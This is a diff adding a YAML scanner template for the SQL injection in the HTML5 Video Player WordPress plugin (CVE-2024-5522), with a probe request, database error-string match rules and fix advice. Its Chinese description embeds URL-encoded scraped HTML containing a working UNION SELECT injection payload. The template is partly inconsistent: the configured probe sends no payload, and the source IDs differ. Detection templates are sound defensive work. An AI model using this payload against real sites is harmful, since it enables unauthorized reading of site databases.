@@ -1,0 +1,80 @@
+Id:
+VulnIde: 'vuln-Tss-18848'
+Name: 'Video Player WordPress插件SQL注入漏洞(CVE-2024-5522)'
+CVEId: 'CVE-2024-5522'
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/wp-json/h5vp/v1/video/0?id='
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      SQL syntax
+      mysql_fetch
+      ORA-01756
+      ORA-00933
+      ORA-00921
+      syntax error at or near
+      Microsoft OLE DB
+      Unclosed quotation mark
+      SQLite3::
+      You have an error in your SQL syntax
+      XPATH syntax error
+      PostgreSQL
+      pg_query()
+      Warning: mysqli
+      System.Data.SqlClient
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-89'
+CvssScore: '8.6'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】Video Player WordPress插件SQL注入漏洞(CVE-2024-5522)
+  
+  【复现要点（语料节选）】
+  %3C!doctype lake%3E%3Cmeta name="paragraphSpacing" content="relax"/%3E%3Cmeta name="doc-version" content="1" /%3E%3Cmeta name="viewport" content="fixed" /%3E%3Cmeta name="typography" content="classic" /%3E%3Ch2 data-lake-id="60dfb8e8f31d0f487633fe8ad863d1a3" id="DZb4I"%3E漏洞描述%3C/h2%3E%3Cp data-lake-id="6ebf9c74c2d0db81b093368e254a51eb"%3E2.5.27之前的HTML5 Video Player WordPress插件在将参数用于SQL语句之前不会对REST路由中的参数进行消毒和转义，从而允许未经身份验证的用户执行SQL注入攻击。%3C/p%3E%3Ch2 data-lake-id="8892daf29ef6bd5ce260b8cd8000e5f3" id="HyrAC"%3E漏洞POC%3C/h2%3E%3Ccard type="block" name="table" value=""%3E%3Ccolgroup%3E%3Ccol%3E%3C/colgroup%3E%3Ctbody%3E%3Ctr style="height: 33px;"%3E%3Ctd%3E%3Cp data-lake-id="218eb3f12cafb994f3be03523efd63df"%3Ehttp://ip/wp-json/h5vp/v1/video/0?id='+union all select concat(0x64617461626173653a,1,0x7c76657273696f6e3a,2,0x7c757365723a,md5({{num}})),2,3,4,5,6,7,8-- %3C/p%3E%3C/td%3E%3C/tr%3E%3C/tbody%3E%3C/table%3E%3C/card%3E%3Cp data-lake-id="5f1b53c7c255bbf9a7932365b7e4f887"%3E%3Cbr /%3E%3Ccursor /%3E%3C/p%3E
+  
+  【判定依据】注入 payload 使数据库报错，响应体出现数据库报错特征即判定。
+  【语料来源】xsssql（xsssql/aid-41199）
+Solution: |-
+  使用参数化查询/预编译语句，严格过滤拼接输入；最小化数据库账户权限；关闭详细错误回显。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=141199
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Video Player WordPress插件SQL注入漏洞(CVE-2024-5522)
+    Description: |
+      【语料描述】Video Player WordPress插件SQL注入漏洞(CVE-2024-5522)
+      
+      【复现要点（语料节选）】
+      %3C!doctype lake%3E%3Cmeta name="paragraphSpacing" content="relax"/%3E%3Cmeta name="doc-version" content="1" /%3E%3Cmeta name="viewport" content="fixed" /%3E%3Cmeta name="typography" content="classic" /%3E%3Ch2 data-lake-id="60dfb8e8f31d0f487633fe8ad863d1a3" id="DZb4I"%3E漏洞描述%3C/h2%3E%3Cp data-lake-id="6ebf9c74c2d0db81b093368e254a51eb"%3E2.5.27之前的HTML5 Video Player WordPress插件在将参数用于SQL语句之前不会对REST路由中的参数进行消毒和转义，从而允许未经身份验证的用户执行SQL注入攻击。%3C/p%3E%3Ch2 data-lake-id="8892daf29ef6bd5ce260b8cd8000e5f3" id="HyrAC"%3E漏洞POC%3C/h2%3E%3Ccard type="block" name="table" value=""%3E%3Ccolgroup%3E%3Ccol%3E%3C/colgroup%3E%3Ctbody%3E%3Ctr style="height: 33px;"%3E%3Ctd%3E%3Cp data-lake-id="218eb3f12cafb994f3be03523efd63df"%3Ehttp://ip/wp-json/h5vp/v1/video/0?id='+union all select concat(0x64617461626173653a,1,0x7c76657273696f6e3a,2,0x7c757365723a,md5({{num}})),2,3,4,5,6,7,8-- %3C/p%3E%3C/td%3E%3C/tr%3E%3C/tbody%3E%3C/table%3E%3C/card%3E%3Cp data-lake-id="5f1b53c7c255bbf9a7932365b7e4f887"%3E%3Cbr /%3E%3Ccursor /%3E%3C/p%3E
+      
+      【判定依据】注入 payload 使数据库报错，响应体出现数据库报错特征即判定。
+      【语料来源】xsssql（xsssql/aid-41199）
+    Solution: |
+      使用参数化查询/预编译语句，严格过滤拼接输入；最小化数据库账户权限；关闭详细错误回显。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: SQL Injection (xsssql aid-41199)
+    Description: |
+      [Corpus] SQL Injection in the component described by the article (aid-41199). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Use parameterized queries / prepared statements and strictly validate user input; apply least-privilege DB accounts; disable verbose error output.
+    AffectedProducts: ""
